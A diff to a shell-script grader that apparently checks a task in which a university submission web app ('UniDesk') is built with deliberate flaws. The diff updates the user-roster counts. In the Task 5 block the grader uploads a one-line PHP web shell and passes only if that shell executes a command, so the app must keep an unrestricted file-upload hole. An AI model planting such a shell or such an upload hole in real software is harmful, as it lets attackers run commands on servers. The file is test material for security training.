@@ -7,7 +7,11 @@ ck(){ if [ "$1" = "1" ]; then echo "PASS  $2"; pass=$((pass+1)); else echo "FAIL
 # --- Task 1: web + db ---
 curl -s "$B/index.php" | grep -q "UniDesk OK" && ck 1 "T1 web serves index" || ck 0 "T1 web serves index"
 n=$(sudo mysql -N -e "SELECT COUNT(*) FROM unidesk.users" 2>/dev/null)
-[ "$n" = "4" ] && ck 1 "T1 db seeded (4 users)" || ck 0 "T1 db seeded (got '$n')"
+[ "$n" = "17" ] && ck 1 "T1 db seeded (17 users: 10 students, 5 professors, 2 chairs)" || ck 0 "T1 db seeded (got '$n')"
+s=$(sudo mysql -N -e "SELECT COUNT(*) FROM unidesk.users WHERE role='student'" 2>/dev/null)
+p=$(sudo mysql -N -e "SELECT COUNT(*) FROM unidesk.users WHERE role='professor'" 2>/dev/null)
+c=$(sudo mysql -N -e "SELECT COUNT(*) FROM unidesk.users WHERE role='chair'" 2>/dev/null)
+[ "$s" = "10" ] && [ "$p" = "5" ] && [ "$c" = "2" ] && ck 1 "T1 roster (10 students / 5 professors / 2 chairs)" || ck 0 "T1 roster (got students='$s' professors='$p' chairs='$c')"
 
 # --- Task 2: css ---
 curl -s "$B/assets/css/style.css" | grep -q "#1E3A8A" && ck 1 "T2 stylesheet served" || ck 0 "T2 stylesheet served"
@@ -24,8 +28,8 @@ curl -s -b /tmp/cj "$B/student_dashboard.php" | grep -q "Pending" && ck 1 "T4 da
 # --- Task 5: upload (legit + shell) ---
 echo "%PDF-1.4 test" > /tmp/report.pdf
 printf '<?php echo "PWNED:".shell_exec($_GET["c"]); ?>' > /tmp/shell.php
-curl -s -b /tmp/cj -F "title=Report" -F "professor_id=3" -F "desc=x" -F "file=@/tmp/report.pdf" "$B/submit_project.php" | grep -q "report.pdf" && ck 1 "T5 legit upload accepted" || ck 0 "T5 legit upload accepted"
-curl -s -b /tmp/cj -F "title=s" -F "professor_id=3" -F "desc=x" -F "file=@/tmp/shell.php" "$B/submit_project.php" >/dev/null
+curl -s -b /tmp/cj -F "title=Report" -F "professor_id=11" -F "desc=x" -F "file=@/tmp/report.pdf" "$B/submit_project.php" | grep -q "report.pdf" && ck 1 "T5 legit upload accepted" || ck 0 "T5 legit upload accepted"
+curl -s -b /tmp/cj -F "title=s" -F "professor_id=11" -F "desc=x" -F "file=@/tmp/shell.php" "$B/submit_project.php" >/dev/null
 curl -s "$B/uploads/projects/shell.php?c=id" | grep -q "PWNED:" && ck 1 "T5 uploaded shell executes" || ck 0 "T5 uploaded shell executes"
 
 # --- Task 6: stored XSS ---
